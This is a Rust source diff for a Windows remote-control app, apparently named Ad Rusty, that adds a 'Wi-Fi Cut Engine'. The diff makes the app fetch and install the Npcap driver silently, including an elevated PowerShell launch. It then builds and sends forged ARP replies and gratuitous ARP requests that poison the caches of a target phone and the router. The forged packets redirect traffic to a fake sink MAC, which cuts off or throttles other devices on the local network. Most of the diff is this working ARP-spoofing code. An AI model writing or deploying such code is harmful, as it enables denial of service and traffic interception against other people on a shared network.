@@ -21,6 +21,24 @@ impl Default for UpdateInstallStatus {
     }
 }
 
+#[derive(Clone, Serialize)]
+pub struct EngineInstallStatus {
+    pub status: String, // "idle" | "installing" | "ready" | "error"
+    pub message: String,
+    #[serde(rename = "npcapAvailable")]
+    pub npcap_available: bool,
+}
+
+impl Default for EngineInstallStatus {
+    fn default() -> Self {
+        Self {
+            status: "idle".to_string(),
+            message: String::new(),
+            npcap_available: false,
+        }
+    }
+}
+
 pub fn is_supported_platform() -> bool {
     cfg!(target_os = "windows")
 }
@@ -79,13 +97,20 @@ mod win {
         fn LockWorkStation() -> i32;
     }
 
+    const LOAD_WITH_ALTERED_SEARCH_PATH: u32 = 0x0000_0008;
+
     #[link(name = "kernel32")]
     extern "system" {
         fn GlobalAlloc(u_flags: u32, dw_bytes: usize) -> *mut c_void;
         fn GlobalLock(h_mem: *mut c_void) -> *mut c_void;
         fn GlobalUnlock(h_mem: *mut c_void) -> i32;
         fn GlobalFree(h_mem: *mut c_void) -> *mut c_void;
-        fn LoadLibraryW(lp_lib_file_name: *const u16) -> *mut c_void;
+        fn SetDllDirectoryW(lp_path_name: *const u16) -> i32;
+        fn LoadLibraryExW(
+            lp_lib_file_name: *const u16,
+            h_file: *mut c_void,
+            dw_flags: u32,
+        ) -> *mut c_void;
         fn GetProcAddress(h_module: *mut c_void, lp_proc_name: *const u8) -> *mut c_void;
     }
 
@@ -1412,6 +1437,15 @@ public class AdRustyAudio {
         OnceLock::new();
     static ARP_WORKER_STARTED: OnceLock<()> = OnceLock::new();
 
+    #[repr(C)]
+    struct PcapIf {
+        next: *mut PcapIf,
+        name: *const std::os::raw::c_char,
+        description: *const std::os::raw::c_char,
+        addresses: *mut c_void,
+        flags: u32,
+    }
+
     type PcapOpenLiveFn = unsafe extern "C" fn(
         *const std::os::raw::c_char,
         std::os::raw::c_int,
@@ -1422,25 +1456,41 @@ public class AdRustyAudio {
     type PcapSendPacketFn =
         unsafe extern "C" fn(*mut c_void, *const u8, std::os::raw::c_int) -> std::os::raw::c_int;
     type PcapCloseFn = unsafe extern "C" fn(*mut c_void);
+    type PcapFindAllDevsFn =
+        unsafe extern "C" fn(*mut *mut PcapIf, *mut std::os::raw::c_char) -> std::os::raw::c_int;
+    type PcapFreeAllDevsFn = unsafe extern "C" fn(*mut PcapIf);
 
     struct NpcapFns {
         open_live: PcapOpenLiveFn,
         send_packet: PcapSendPacketFn,
         close: PcapCloseFn,
+        find_all_devs: Option<PcapFindAllDevsFn>,
+        free_all_devs: Option<PcapFreeAllDevsFn>,
     }
 
     fn load_npcap_fns() -> Option<NpcapFns> {
         let sys_root = std::env::var("SystemRoot").unwrap_or_else(|_| "C:\\Windows".to_string());
+        let npcap_dir = format!("{}\\System32\\Npcap", sys_root);
         let candidates = [
-            format!("{}\\System32\\Npcap\\wpcap.dll", sys_root),
+            format!("{}\\wpcap.dll", npcap_dir),
             format!("{}\\System32\\wpcap.dll", sys_root),
             "wpcap.dll".to_string(),
         ];
         unsafe {
+            // Ensure Windows resolves Packet.dll from System32\Npcap alongside wpcap.dll!
+            if std::path::Path::new(&npcap_dir).is_dir() {
+                let wide_dir = to_wide_null(&npcap_dir);
+                let _ = SetDllDirectoryW(wide_dir.as_ptr());
+            }
             let mut hmod: *mut c_void = std::ptr::null_mut();
             for path in &candidates {
                 let wide = to_wide_null(path);
-                let h = LoadLibraryW(wide.as_ptr());
+                let flags = if path.contains('\\') {
+                    LOAD_WITH_ALTERED_SEARCH_PATH
+                } else {
+                    0
+                };
+                let h = LoadLibraryExW(wide.as_ptr(), std::ptr::null_mut(), flags);
                 if !h.is_null() {
                     hmod = h;
                     break;
@@ -1455,18 +1505,163 @@ public class AdRustyAudio {
             if p_open.is_null() || p_send.is_null() || p_close.is_null() {
                 return None;
             }
+            let p_find = GetProcAddress(hmod, b"pcap_findalldevs\0".as_ptr());
+            let p_free = GetProcAddress(hmod, b"pcap_freealldevs\0".as_ptr());
             Some(NpcapFns {
                 open_live: std::mem::transmute::<*mut c_void, PcapOpenLiveFn>(p_open),
                 send_packet: std::mem::transmute::<*mut c_void, PcapSendPacketFn>(p_send),
                 close: std::mem::transmute::<*mut c_void, PcapCloseFn>(p_close),
+                find_all_devs: if p_find.is_null() {
+                    None
+                } else {
+                    Some(std::mem::transmute::<*mut c_void, PcapFindAllDevsFn>(p_find))
+                },
+                free_all_devs: if p_free.is_null() {
+                    None
+                } else {
+                    Some(std::mem::transmute::<*mut c_void, PcapFreeAllDevsFn>(p_free))
+                },
             })
         }
     }
 
-    fn is_npcap_present() -> bool {
-        let sys_root = std::env::var("SystemRoot").unwrap_or_else(|_| "C:\\Windows".to_string());
-        std::path::Path::new(&format!("{}\\System32\\Npcap\\wpcap.dll", sys_root)).exists()
-            || std::path::Path::new(&format!("{}\\System32\\wpcap.dll", sys_root)).exists()
+    fn resolve_npcap_device_name(npcap: &NpcapFns, interface_guid: &str) -> Option<String> {
+        let norm_guid = interface_guid.trim().to_ascii_uppercase();
+        let bare_guid = norm_guid.trim_matches(['{', '}']);
+        if let (Some(find_fn), Some(free_fn)) = (npcap.find_all_devs, npcap.free_all_devs) {
+            let mut alldevs: *mut PcapIf = std::ptr::null_mut();
+            let mut errbuf = [0 as std::os::raw::c_char; 256];
+            let rc = unsafe { find_fn(&mut alldevs, errbuf.as_mut_ptr()) };
+            if rc == 0 && !alldevs.is_null() {
+                let mut matched: Option<String> = None;
+                let mut cur = alldevs;
+                while !cur.is_null() {
+                    unsafe {
+                        if !(*cur).name.is_null() {
+                            if let Ok(name_str) = std::ffi::CStr::from_ptr((*cur).name).to_str() {
+                                let upper = name_str.to_ascii_uppercase();
+                                if !bare_guid.is_empty() && upper.contains(bare_guid) {
+                                    matched = Some(name_str.to_string());
+                                    break;
+                                }
+                            }
+                        }
+                        cur = (*cur).next;
+                    }
+                }
+                unsafe { free_fn(alldevs) };
+                if matched.is_some() {
+                    return matched;
+                }
+            }
+        }
+        if !interface_guid.trim().is_empty() {
+            let trimmed = interface_guid.trim();
+            if trimmed.starts_with('{') {
+                return Some(format!("\\Device\\NPF_{}", trimmed));
+            }
+            return Some(format!("\\Device\\NPF_{{{}}}", trimmed));
+        }
+        None
+    }
+
+    pub fn is_npcap_present() -> bool {
+        load_npcap_fns().is_some()
+    }
+
+    pub fn install_npcap_engine(status_arc: Arc<RwLock<EngineInstallStatus>>) {
+        let set_st = |st: &str, msg: &str, ok: bool| {
+            if let Ok(mut g) = status_arc.write() {
+                g.status = st.to_string();
+                g.message = msg.to_string();
+                g.npcap_available = ok;
+            }
+        };
+
+        if load_npcap_fns().is_some() {
+            set_st("ready", "Wi-Fi Cut Engine is active", true);
+            ensure_arp_worker_running();
+            return;
+        }
+
+        set_st("installing", "Installing Npcap packet engine...", false);
+
+        // 1. Try Windows built-in winget first (fast, official Insecure.Npcap package)
+        let _ = Command::new("winget")
+            .args([
+                "install",
+                "--id",
+                "Insecure.Npcap",
+                "-e",
+                "--accept-package-agreements",
+                "--accept-source-agreements",
+            ])
+            .creation_flags(CREATE_NO_WINDOW)
+            .status();
+
+        if load_npcap_fns().is_some() {
+            let _ = scan_wifi_network();
+            ensure_arp_worker_running();
+            set_st("ready", "Wi-Fi Cut Engine installed & active", true);
+            return;
+        }
+
+        // 2. Fallback: fetch official Npcap installer directly from npcap.com & run elevated
+        set_st("installing", "Downloading official Npcap setup...", false);
+        let mut dl_url = "https://npcap.com/dist/npcap-1.80.exe".to_string();
+        if let Ok(html) = https_get_string("https://npcap.com/#download") {
+            if let Some(pos) = html.find("dist/npcap-") {
+                let tail = &html[pos..];
+                if let Some(end) = tail.find(".exe") {
+                    let candidate = &tail[..end + 4];
+                    if candidate.len() < 48 && candidate.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '/' | '-' | '.' | '_')) {
+                        dl_url = format!("https://npcap.com/{}", candidate);
+                    }
+                }
+            }
+        }
+
+        let setup_path = std::env::temp_dir().join("ad-rusty-npcap-setup.exe");
+        let dummy_status = Arc::new(RwLock::new(UpdateInstallStatus::default()));
+        if download_file_with_progress(
+            &dl_url,
+            &setup_path,
+            100_000,
+            "Downloading Npcap...",
+            &dummy_status,
+        )
+        .is_err()
+        {
+            set_st(
+                "error",
+                "Could not download Npcap. Please install from npcap.com",
+                false,
+            );
+            return;
+        }
+
+        set_st("installing", "Approve Npcap setup prompt on PC...", false);
+        let setup_esc = setup_path.to_string_lossy().replace('\'', "''");
+        let run_script = format!(
+            "$ErrorActionPreference='SilentlyContinue'; \
+             $p = Start-Process -FilePath '{path}' -Verb RunAs -PassThru -Wait; \
+             if ($p) {{ Write-Output 'DONE' }}",
+            path = setup_esc
+        );
+        let _ = run_powershell_silent(&run_script);
+        let _ = std::fs::remove_file(&setup_path);
+
+        if load_npcap_fns().is_some() {
+            let _ = scan_wifi_network();
+            ensure_arp_worker_running();
+            set_st("ready", "Wi-Fi Cut Engine installed & active", true);
+        } else {
+            set_st(
+                "error",
+                "Npcap setup did not complete. Please finish install and tap Refresh.",
+                false,
+            );
+        }
     }
 
     fn parse_mac_bytes(mac: &str) -> Option<[u8; 6]> {
@@ -1490,7 +1685,8 @@ public class AdRustyAudio {
         Some(parsed.octets())
     }
 
-    fn build_arp_reply(
+    fn build_arp_packet(
+        opcode: u16,
         dst_mac: [u8; 6],
         src_mac: [u8; 6],
         sender_mac: [u8; 6],
@@ -1509,13 +1705,78 @@ public class AdRustyAudio {
         pkt[17] = 0x00; // IPv4
         pkt[18] = 6;
         pkt[19] = 4;
-        pkt[20] = 0x00;
-        pkt[21] = 0x02; // Opcode: ARP Reply
+        pkt[20] = (opcode >> 8) as u8;
+        pkt[21] = (opcode & 0xFF) as u8;
         pkt[22..28].copy_from_slice(&sender_mac);
         pkt[28..32].copy_from_slice(&sender_ip);
         pkt[32..38].copy_from_slice(&target_mac);
         pkt[38..42].copy_from_slice(&target_ip);
         pkt
+    }
+
+    fn build_arp_reply(
+        dst_mac: [u8; 6],
+        src_mac: [u8; 6],
+        sender_mac: [u8; 6],
+        sender_ip: [u8; 4],
+        target_mac: [u8; 6],
+        target_ip: [u8; 4],
+    ) -> [u8; 42] {
+        build_arp_packet(2, dst_mac, src_mac, sender_mac, sender_ip, target_mac, target_ip)
+    }
+
+    fn send_cut_packets(
+        npcap: &NpcapFns,
+        handle: *mut c_void,
+        local_mac: [u8; 6],
+        sink_mac: [u8; 6],
+        gw_ip: [u8; 4],
+        gw_mac: [u8; 6],
+        target_ip: [u8; 4],
+        target_mac: [u8; 6],
+    ) {
+        // 1. Target phone -> redirect gateway IP to our PC MAC (strict eth_src == arp_src; Windows drops forwarded traffic)
+        let to_target_local = build_arp_reply(
+            target_mac, local_mac, local_mac, gw_ip, target_mac, target_ip,
+        );
+        // 2. Target phone -> redirect gateway IP to non-routing sink MAC (strict eth_src == arp_src)
+        let to_target_sink = build_arp_reply(
+            target_mac, sink_mac, sink_mac, gw_ip, target_mac, target_ip,
+        );
+        // 3. Router -> redirect target IP to sink MAC via ARP Reply
+        let to_gw_reply = build_arp_reply(
+            gw_mac, sink_mac, sink_mac, target_ip, gw_mac, gw_ip,
+        );
+        // 4. Router -> Gratuitous ARP Request (updates strict routers that ignore unsolicited replies)
+        let to_gw_req = build_arp_packet(
+            1, gw_mac, sink_mac, sink_mac, target_ip, [0; 6], gw_ip,
+        );
+        unsafe {
+            (npcap.send_packet)(handle, to_target_local.as_ptr(), 42);
+            (npcap.send_packet)(handle, to_target_sink.as_ptr(), 42);
+            (npcap.send_packet)(handle, to_gw_reply.as_ptr(), 42);
+            (npcap.send_packet)(handle, to_gw_req.as_ptr(), 42);
+        }
+    }
+
+    fn send_restore_packets(
+        npcap: &NpcapFns,
+        handle: *mut c_void,
+        gw_ip: [u8; 4],
+        gw_mac: [u8; 6],
+        target_ip: [u8; 4],
+        target_mac: [u8; 6],
+    ) {
+        let to_target = build_arp_reply(
+            target_mac, gw_mac, gw_mac, gw_ip, target_mac, target_ip,
+        );
+        let to_gw = build_arp_reply(
+            gw_mac, target_mac, target_mac, target_ip, gw_mac, gw_ip,
+        );
+        unsafe {
+            (npcap.send_packet)(handle, to_target.as_ptr(), 42);
+            (npcap.send_packet)(handle, to_gw.as_ptr(), 42);
+        }
     }
 
     fn network_controls_file() -> PathBuf {
@@ -1603,8 +1864,12 @@ public class AdRustyAudio {
         ARP_WORKER_STARTED.get_or_init(|| {
             std::thread::spawn(|| {
                 let mut tick: u64 = 0;
+                let mut open_handle: *mut c_void = std::ptr::null_mut();
+                let mut open_guid = String::new();
+                let mut cached_npcap: Option<NpcapFns> = None;
+
                 loop {
-                    std::thread::sleep(std::time::Duration::from_millis(200));
+                    std::thread::sleep(std::time::Duration::from_millis(150));
                     tick = tick.wrapping_add(1);
 
                     let rules_snapshot: Vec<(String, DeviceNetRule)> = {
@@ -1635,6 +1900,13 @@ public class AdRustyAudio {
                     };
 
                     if rules_snapshot.is_empty() {
+                        if !open_handle.is_null() {
+                            if let Some(ref npcap) = cached_npcap {
+                                unsafe { (npcap.close)(open_handle) };
+                            }
+                            open_handle = std::ptr::null_mut();
+                            open_guid.clear();
+                        }
                         continue;
                     }
 
@@ -1651,7 +1923,10 @@ public class AdRustyAudio {
                         continue;
                     }
 
-                    let Some(npcap) = load_npcap_fns() else {
+                    if cached_npcap.is_none() {
+                        cached_npcap = load_npcap_fns();
+                    }
+                    let Some(ref npcap) = cached_npcap else {
                         continue;
                     };
                     let (Some(local_mac), Some(gw_ip), Some(gw_mac)) = (
@@ -1662,21 +1937,30 @@ public class AdRustyAudio {
                         continue;
                     };
 
-                    let dev_name = format!("\\Device\\NPF_{}", ctx.interface_guid);
-                    let Ok(c_dev) = std::ffi::CString::new(dev_name) else {
-                        continue;
-                    };
-                    let mut errbuf = [0 as std::os::raw::c_char; 256];
-                    let handle = unsafe {
-                        (npcap.open_live)(c_dev.as_ptr(), 128, 0, 10, errbuf.as_mut_ptr())
-                    };
-                    if handle.is_null() {
-                        continue;
+                    if open_handle.is_null() || open_guid != ctx.interface_guid {
+                        if !open_handle.is_null() {
+                            unsafe { (npcap.close)(open_handle) };
+                            open_handle = std::ptr::null_mut();
+                        }
+                        let Some(dev_name) = resolve_npcap_device_name(npcap, &ctx.interface_guid)
+                        else {
+                            continue;
+                        };
+                        let Ok(c_dev) = std::ffi::CString::new(dev_name) else {
+                            continue;
+                        };
+                        let mut errbuf = [0 as std::os::raw::c_char; 256];
+                        open_handle = unsafe {
+                            (npcap.open_live)(c_dev.as_ptr(), 128, 1, 10, errbuf.as_mut_ptr())
+                        };
+                        if open_handle.is_null() {
+                            continue;
+                        }
+                        open_guid = ctx.interface_guid.clone();
                     }
 
-                    // 2-second (10 ticks x 200ms) pacing window for speed throttling
-                    let phase_in_cycle = tick % 10;
-                    // Locally administered non-routing sink MAC for clean Wi-Fi pause
+                    // Tight 1.2-second (8 ticks x 150ms) pacing window for speed throttling
+                    let phase_in_cycle = tick % 8;
                     let sink_mac: [u8; 6] = [
                         0x02,
                         local_mac[1] ^ 0x5A,
@@ -1697,56 +1981,56 @@ public class AdRustyAudio {
                         };
 
                         let should_restore = !rule.blocked && rule.speed_limit_percent >= 100;
-                        let should_pause = if rule.blocked || rule.speed_limit_percent == 0 {
-                            // Refresh ARP cut every 800ms (every 4 ticks)
-                            tick % 4 == 0
-                        } else if rule.speed_limit_percent < 100 {
-                            // Speed throttling duty-cycle: allow first (pct/10) slots, pause remaining slots
-                            let allow_slots = ((rule.speed_limit_percent as u64) + 5) / 10;
-                            phase_in_cycle >= allow_slots.clamp(1, 9)
-                        } else {
-                            false
-                        };
-
                         if should_restore {
-                            let to_target = build_arp_reply(
-                                target_mac, local_mac, gw_mac, gw_ip, target_mac, target_ip,
+                            send_restore_packets(
+                                npcap,
+                                open_handle,
+                                gw_ip,
+                                gw_mac,
+                                target_ip,
+                                target_mac,
                             );
-                            let to_gw = build_arp_reply(
-                                gw_mac, local_mac, target_mac, target_ip, gw_mac, gw_ip,
-                            );
-                            unsafe {
-                                (npcap.send_packet)(handle, to_target.as_ptr(), 42);
-                                (npcap.send_packet)(handle, to_gw.as_ptr(), 42);
+                        } else if rule.blocked || rule.speed_limit_percent == 0 {
+                            // Aggressive 300ms refresh keeps Android/iOS & strict Fibre routers completely cut
+                            if tick % 2 == 0 {
+                                send_cut_packets(
+                                    npcap,
+                                    open_handle,
+                                    local_mac,
+                                    sink_mac,
+                                    gw_ip,
+                                    gw_mac,
+                                    target_ip,
+                                    target_mac,
+                                );
                             }
-                        } else if should_pause {
-                            let to_target = build_arp_reply(
-                                target_mac, local_mac, sink_mac, gw_ip, target_mac, target_ip,
-                            );
-                            let to_gw = build_arp_reply(
-                                gw_mac, local_mac, sink_mac, target_ip, gw_mac, gw_ip,
-                            );
-                            unsafe {
-                                (npcap.send_packet)(handle, to_target.as_ptr(), 42);
-                                (npcap.send_packet)(handle, to_gw.as_ptr(), 42);
-                            }
-                        } else if rule.speed_limit_percent < 100 && phase_in_cycle == 0 {
-                            // Beginning of each allowed throttle burst: briefly restore real gateway MAC
-                            let to_target = build_arp_reply(
-                                target_mac, local_mac, gw_mac, gw_ip, target_mac, target_ip,
-                            );
-                            let to_gw = build_arp_reply(
-                                gw_mac, local_mac, target_mac, target_ip, gw_mac, gw_ip,
-                            );
-                            unsafe {
-                                (npcap.send_packet)(handle, to_target.as_ptr(), 42);
-                                (npcap.send_packet)(handle, to_gw.as_ptr(), 42);
+                        } else if rule.speed_limit_percent < 100 {
+                            let allow_slots =
+                                (((rule.speed_limit_percent as u64) * 8) / 100).clamp(1, 7);
+                            if phase_in_cycle == 0 {
+                                send_restore_packets(
+                                    npcap,
+                                    open_handle,
+                                    gw_ip,
+                                    gw_mac,
+                                    target_ip,
+                                    target_mac,
+                                );
+                            } else if phase_in_cycle >= allow_slots
+                                && (phase_in_cycle == allow_slots || tick % 2 == 0)
+                            {
+                                send_cut_packets(
+                                    npcap,
+                                    open_handle,
+                                    local_mac,
+                                    sink_mac,
+                                    gw_ip,
+                                    gw_mac,
+                                    target_ip,
+                                    target_mac,
+                                );
                             }
                         }
-                    }
-
-                    unsafe {
-                        (npcap.close)(handle);
                     }
                 }
             });
@@ -2181,6 +2465,16 @@ mod win {
             guard.error = Some("Live desktop OTA runs on Windows".to_string());
         }
     }
+    pub fn is_npcap_present() -> bool {
+        false
+    }
+    pub fn install_npcap_engine(status_arc: Arc<RwLock<EngineInstallStatus>>) {
+        if let Ok(mut g) = status_arc.write() {
+            g.status = "error".to_string();
+            g.message = "Wi-Fi Cut Engine setup runs on Windows PC".to_string();
+            g.npcap_available = false;
+        }
+    }
     pub fn download_and_install_update(
         _url: String,
         status_arc: Arc<RwLock<UpdateInstallStatus>>,
@@ -2195,13 +2489,13 @@ mod win {
 pub use win::{
     apply_device_network_control, download_and_apply_web_ota, download_and_install_update,
     focus_app_window, get_audio_and_brightness_snapshot, get_bluetooth_enabled,
-    get_system_metrics, https_get_string, kill_process, launch_app, launch_scrcpy,
-    list_running_processes, load_saved_network_controls, lock_workstation, mouse_click,
-    mouse_scroll, move_mouse_absolute, move_mouse_relative, open_external_url,
-    read_clipboard_text, scan_installed_apps, scan_wifi_network, send_hotkey, send_media_key,
-    set_app_channel_volume, set_bluetooth_enabled, set_brightness, set_default_audio_device,
-    set_master_volume, set_mic_mute, try_acquire_single_instance, web_ota_dir,
-    write_clipboard_text,
+    get_system_metrics, https_get_string, install_npcap_engine, is_npcap_present, kill_process,
+    launch_app, launch_scrcpy, list_running_processes, load_saved_network_controls,
+    lock_workstation, mouse_click, mouse_scroll, move_mouse_absolute, move_mouse_relative,
+    open_external_url, read_clipboard_text, scan_installed_apps, scan_wifi_network, send_hotkey,
+    send_media_key, set_app_channel_volume, set_bluetooth_enabled, set_brightness,
+    set_default_audio_device, set_master_volume, set_mic_mute, try_acquire_single_instance,
+    web_ota_dir, write_clipboard_text,
 };
 
 pub fn handle_touchpad_payload(payload: &Value) {
